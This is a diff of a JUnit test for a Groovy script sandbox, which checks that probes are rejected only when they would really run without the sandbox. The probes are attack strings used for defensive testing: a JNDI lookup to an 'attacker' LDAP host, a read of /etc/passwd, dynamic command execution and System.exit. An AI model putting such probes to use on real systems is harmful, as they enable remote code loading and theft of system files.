@@ -6,10 +6,15 @@ import cn.hutool.extra.spring.SpringUtil;
 import groovy.lang.*;
 import org.codehaus.groovy.control.CompilationFailedException;
 import org.junit.*;
+import org.junit.rules.TemporaryFolder;
 
+import java.io.File;
+import java.io.IOException;
 import java.lang.reflect.Field;
 import java.lang.reflect.Method;
 import java.lang.reflect.Proxy;
+import java.nio.charset.StandardCharsets;
+import java.nio.file.Files;
 import java.util.concurrent.*;
 import java.util.concurrent.atomic.AtomicReference;
 import java.util.concurrent.Callable;
@@ -20,18 +25,80 @@ import java.util.concurrent.Callable;
  */
 public class ScriptSandboxConfigurationTest {
 
+    @Rule
+    public TemporaryFolder temporaryFolder = new TemporaryFolder();
+
+    /** Written into the probe file and read back by the unsandboxed shell, proving the file probes really do IO. */
+    private static final String PROBE_FILE_CONTENT = "dp-sandbox-file-probe";
+
+    /**
+     * Every compile-time check of SecureASTCustomizer throws a SecurityException, but Groovy surfaces it as a
+     * MultipleCompilationErrorsException that carries it in the error text only (getCause() is empty). A plain compile
+     * error (syntax, unknown variable) is the same exception type without this marker.
+     */
+    private static final String COMPILE_TIME_REJECTION_MARKER = "java.lang.SecurityException";
+
     private Object evaluate(String script) {
         GroovyShell shell = ScriptSandboxConfiguration.createGroovyShell(new Binding());
         return shell.evaluate(script);
     }
 
+    /**
+     * Accepts only what the sandbox itself produces: the compile-time checks ({@link CompilationFailedException}
+     * carrying the marker) or the runtime metaclass guards (a direct {@link SecurityException}). Any other failure
+     * means the probe broke on its own and says nothing about the sandbox.
+     */
     private void assertRejected(String script) {
         try {
             evaluate(script);
             Assert.fail("Script should have been rejected by sandbox: " + script);
-        } catch (Exception expected) {
-            // The sandbox rejects at compile time with CompilationFailedException/SecurityException
+        } catch (CompilationFailedException expected) {
+            Assert.assertTrue("compile failure, but not a sandbox rejection, for: " + script + " -> " + expected.getMessage(),
+                    String.valueOf(expected.getMessage()).contains(COMPILE_TIME_REJECTION_MARKER));
+        } catch (SecurityException expected) {
+            // the runtime metaclass guard (command execution / reflection backstop)
+        } catch (Exception notFromTheSandbox) {
+            Assert.fail("Script failed for another reason than the sandbox for: " + script + " -> " + notFromTheSandbox);
         }
+    }
+
+    /**
+     * Evaluates the probe with a shell that has no sandbox and fails the test when the probe cannot run there.
+     * A rejection only proves something for a probe that would otherwise have run: a script that fails on its own
+     * (private constructor, missing provider, ...) stays "rejected" even after its blacklist entry is deleted.
+     */
+    private Object evaluateWithoutSandbox(String script) {
+        try {
+            return new GroovyShell().evaluate(script);
+        } catch (Throwable probeIsBroken) {
+            Assert.fail("probe cannot run without the sandbox, so its rejection would prove nothing: " + script
+                    + " -> " + probeIsBroken);
+            return null;
+        }
+    }
+
+    private void assertRejectedThoughEvaluatesTo(Object expectedWithoutSandbox, String script) {
+        Assert.assertEquals("probe result without the sandbox for: " + script,
+                expectedWithoutSandbox, evaluateWithoutSandbox(script));
+        assertRejected(script);
+    }
+
+    private void assertRejectedThoughReturns(Class<?> expectedType, String script) {
+        Object plain = evaluateWithoutSandbox(script);
+        Assert.assertTrue("probe must return a " + expectedType.getSimpleName() + " without the sandbox for: " + script
+                + " but returned " + plain, expectedType.isInstance(plain));
+        assertRejected(script);
+    }
+
+    private static String groovyLiteral(String value) {
+        return "'" + value.replace("\\", "\\\\").replace("'", "\\'") + "'";
+    }
+
+    /** A file that exists for the duration of the test, as a Groovy string literal. */
+    private String existingProbeFile() throws IOException {
+        File probe = temporaryFolder.newFile("sandbox-probe.txt");
+        Files.write(probe.toPath(), PROBE_FILE_CONTENT.getBytes(StandardCharsets.UTF_8));
+        return groovyLiteral(probe.getAbsolutePath());
     }
 
     @Test
@@ -96,22 +163,34 @@ public class ScriptSandboxConfigurationTest {
 
     @Test
     public void sandboxBlocksReflection() {
-        assertRejected("Class.forName('java.lang.Runtime')");
-        assertRejected("import java.lang.reflect.Method; Method m = null");
+        assertRejectedThoughEvaluatesTo(java.lang.Runtime.class, "Class.forName('java.lang.Runtime')");
+        assertRejectedThoughEvaluatesTo(null, "import java.lang.reflect.Method; Method m = null");
     }
 
     @Test
     public void sandboxBlocksDynamicMethodNames() {
         // GString 动态方法名无法静态检查 —— fail-closed 拒绝，不允许绕过方法名黑名单
+        // not run without the sandbox: it would launch a real command
         assertRejected("def n = 'execute'; 'ls'.\"$n\"()");
-        assertRejected("def n = 'forName'; Class.\"$n\"('java.lang.Runtime')");
+        assertRejectedThoughEvaluatesTo(java.lang.Runtime.class, "def n = 'forName'; Class.\"$n\"('java.lang.Runtime')");
     }
 
+    /**
+     * JNDI is a classic remote-class-loading entry. A lookup needs a reachable directory service, so the probes stop
+     * at obtaining the contexts: a plain shell constructs both (the JDK initializes them lazily) and the sandbox must
+     * refuse the blacklisted types.
+     *
+     * <p>Constructing a type of a star-import-blacklisted package (javax.naming) is refused twice, by the type name and
+     * by the package, so the bare class reference is the probe that pins the type-name entry on its own.
+     */
     @Test
-    public void sandboxBlocksJndiLookup() {
-        assertRejected("new javax.naming.InitialContext().lookup('ldap://attacker/x')");
-        assertRejected("import javax.naming.Context; Context c = null");
-        assertRejected("new javax.naming.directory.InitialDirContext()");
+    public void sandboxBlocksJndiEntryPoints() {
+        assertRejectedThoughEvaluatesTo("javax.naming.InitialContext",
+                "def c = javax.naming.InitialContext; return c.name");
+        assertRejectedThoughReturns(javax.naming.Context.class, "new javax.naming.InitialContext()");
+        assertRejectedThoughEvaluatesTo(null, "import javax.naming.Context; Context c = null");
+        assertRejectedThoughReturns(javax.naming.directory.DirContext.class,
+                "new javax.naming.directory.InitialDirContext()");
     }
 
     @Test
@@ -125,26 +204,36 @@ public class ScriptSandboxConfigurationTest {
     }
 
     @Test
-    public void sandboxBlocksFileAccess() {
-        assertRejected("new java.io.File('/etc/passwd').text");
-        assertRejected("new java.nio.file.Files()");
+    public void sandboxBlocksFileAccess() throws Exception {
+        String path = existingProbeFile();
+        String viaIoFile = "new java.io.File(" + path + ").text";
+        String viaNioFiles = "java.nio.file.Files.readString(java.nio.file.Path.of(" + path + "))";
+        // both probes really read the file when the sandbox is off
+        assertRejectedThoughEvaluatesTo(PROBE_FILE_CONTENT, viaIoFile);
+        assertRejectedThoughEvaluatesTo(PROBE_FILE_CONTENT, viaNioFiles);
+        // a call on a java.io / java.nio.file type is also refused by the star-import blacklist, so the bare class
+        // references are the probes that pin these type-name entries on their own
+        assertRejectedThoughEvaluatesTo("java.io.File", "def c = java.io.File; return c.name");
+        assertRejectedThoughEvaluatesTo("java.nio.file.Files", "def c = java.nio.file.Files; return c.name");
     }
 
     @Test
     public void sandboxBlocksGroovyEval() {
-        assertRejected("Eval.me('1+1')");
+        assertRejectedThoughEvaluatesTo(2, "Eval.me('1+1')");
+        assertRejectedThoughEvaluatesTo(2, "new GroovyShell().evaluate('1+1')");
+        // not run without the sandbox: it would terminate the test JVM
         assertRejected("new GroovyShell().evaluate('System.exit(0)')");
     }
 
     @Test
     public void sandboxBlocksMethodPointer() {
-        assertRejected("def m = this.&hashCode; m()");
+        assertRejectedThoughReturns(Integer.class, "def m = this.&hashCode; m()");
     }
 
     @Test
     public void sandboxBlocksThreadCreation() {
-        assertRejected("new Thread({}).start()");
-        assertRejected("Thread.sleep(100)");
+        assertRejectedThoughEvaluatesTo(null, "new Thread({}).start()");
+        assertRejectedThoughEvaluatesTo(null, "Thread.sleep(100)");
     }
 
     @Test
@@ -415,8 +504,8 @@ public class ScriptSandboxConfigurationTest {
 
     @Test
     public void classLiteralOfABlacklistedTypeIsRejected() {
-        assertRejected("def c = java.lang.System; c.currentTimeMillis()");
-        assertRejected("def c = java.lang.Runtime; c.availableProcessors()");
+        assertRejectedThoughEvaluatesTo("java.lang.System", "def c = java.lang.System; return c.name");
+        assertRejectedThoughEvaluatesTo("java.lang.Runtime", "def c = java.lang.Runtime; return c.name");
     }
 
 }
